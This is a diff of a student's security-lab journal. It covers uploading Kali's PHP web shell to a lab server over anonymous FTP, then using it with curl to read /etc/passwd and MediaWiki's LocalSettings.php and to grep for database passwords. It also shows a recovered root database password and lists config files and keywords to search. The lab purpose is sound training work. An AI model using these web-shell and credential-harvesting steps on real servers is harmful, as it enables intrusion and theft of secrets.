@@ -30,7 +30,7 @@ Steps:
 
 * I then repeated to process to make a backdoor on the web server
 1. Used the simple php backdoor provided by Kali at `/usr/share/webshells/php/simple-backdoor.php`
-   1. Used `cp` to copy the backdoor to my tech journal under a different name `cp simple.backdoor.php ~/sec-350/tech-journal/sec-350/week7/Deane_BD.php`
+   1. Used `cp` to copy the backdoor to my tech journal under a different name `cp simple-backdoor.php ~/sec-350/tech-journal/sec-350/week7/Deane_BD.php`
 2. I then repeated the same process
    1. `ftp anonymous@10.0.5.25`
    2. `cd upload`
@@ -39,3 +39,44 @@ Steps:
 3. To test this either curl the web server or directly search it with `curl http://10.0.5.25/upload/Deane_BD.php?cmd=cat+/etc/passwd`
 
 ![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/a6779abb-1ead-4cad-bf8f-f3573d254090)
+
+## Sensitive data on mediawiki
+
+Results:
+```
+## Database settings
+$wgDBtype = "mysql";
+$wgDBserver = "localhost";
+$wgDBname = "mediawiki";
+$wgDBuser = "root";
+$wgDBpassword = "1Tookie";
+```
+### Way 1
+
+Use `ls` and `cat` to move around the web server until you find `LocalSetting.php` this is where the user DB username and password are stored FOR MEDIAWIKIS
+* `curl http://10.0.5.25/upload/Deane_BD.php?cmd=cat+/var/www/html/LocalSettings.php`
+
+### Way 2
+
+Use `grep` to search for keywords like wgDBpassword
+* `curl http://10.0.5.25/upload/Deane_BD.php?cmd=grep+-r+"wgDBuser"+/var/www/`
+* `curl http://10.0.5.25/upload/Deane_BD.php?cmd=grep+-r+"wgDBpassword"+/var/www/`
+
+```
+## Common Configuration Files
+config.php
+db.php
+settings.php
+wp-config.php (for WordPress)
+LocalSettings.php (for MediaWiki)
+.env files (used in many modern applications)
+
+## Common Keywords
+DB_PASS
+DB_PASSWORD
+MYSQL_PASSWORD
+sql_pass
+database_password
+```
+
+
